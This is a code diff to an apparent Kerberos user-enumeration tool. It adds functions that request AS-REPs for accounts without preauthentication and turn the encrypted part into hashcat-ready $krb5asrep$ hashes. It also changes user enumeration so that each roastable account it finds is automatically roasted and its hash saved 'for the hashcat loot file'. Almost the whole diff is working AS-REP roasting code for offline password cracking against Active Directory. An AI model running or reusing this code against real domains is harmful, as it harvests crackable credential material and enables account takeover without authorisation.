@@ -197,6 +197,40 @@ def probe_principal(host: str, user: str, realm: str,
     return classify(resp)
 
 
+def extract_asrep_hash(resp: bytes, user: str, realm: str) -> str | None:
+    """Build the hashcat $krb5asrep$ string from an AS-REP, for offline AS-REP
+    roasting (mode 18200, etype 23). The enc-part cipher is checksum(16) || edata."""
+    if not resp or resp[0] != 0x6B:
+        return None
+    try:
+        encpart = _find_ctx(_unwrap_app(resp), 6)        # [6] enc-part
+        if encpart is None:
+            return None
+        _, encseq, _ = _read_tlv(encpart, 0)             # EncryptedData SEQUENCE
+        etype_ctx, cipher_ctx = _find_ctx(encseq, 0), _find_ctx(encseq, 2)
+        if etype_ctx is None or cipher_ctx is None:
+            return None
+        _, etv, _ = _read_tlv(etype_ctx, 0)
+        etype = int.from_bytes(etv, "big")
+        _, cipher, _ = _read_tlv(cipher_ctx, 0)          # OCTET STRING content
+    except (IndexError, ValueError):
+        return None
+    if etype == 23:                                      # RC4 — hashcat 18200
+        return f"$krb5asrep$23${user}@{realm}:{cipher[:16].hex()}${cipher[16:].hex()}"
+    if etype in (17, 18):                                # AES — tag etype for the operator
+        return f"$krb5asrep${etype}${user}@{realm}:{cipher.hex()}"
+    return None
+
+
+def asrep_roast(host: str, user: str, realm: str, timeout: float = 5) -> str | None:
+    """Request an AS-REP for a (roastable) principal and return its hashcat hash."""
+    try:
+        resp = _send(host, build_as_req(user, realm), timeout)
+    except OSError:
+        return None
+    return extract_asrep_hash(resp, user, realm)
+
+
 # A discovered account carries the state's flags for the identity model.
 _STATE_FLAGS = {"roastable": ["asrep_roastable"], "disabled": ["disabled"]}
 
@@ -232,6 +266,11 @@ def enumerate_users(host: str, realm: str, usernames: list[str],
     for u in usernames:
         state, _ = probe_principal(host, u, realm, timeout)
         if state in ("valid", "disabled", "roastable"):
-            found.append({"username": u, "domain": domain, "rid": None,
-                          "flags": list(_STATE_FLAGS.get(state, []))})
+            acc = {"username": u, "domain": domain, "rid": None,
+                   "flags": list(_STATE_FLAGS.get(state, []))}
+            if state == "roastable":
+                h = asrep_roast(host, u, realm, timeout)
+                if h:
+                    acc["asrep_hash"] = h           # for the hashcat loot file
+            found.append(acc)
     return found
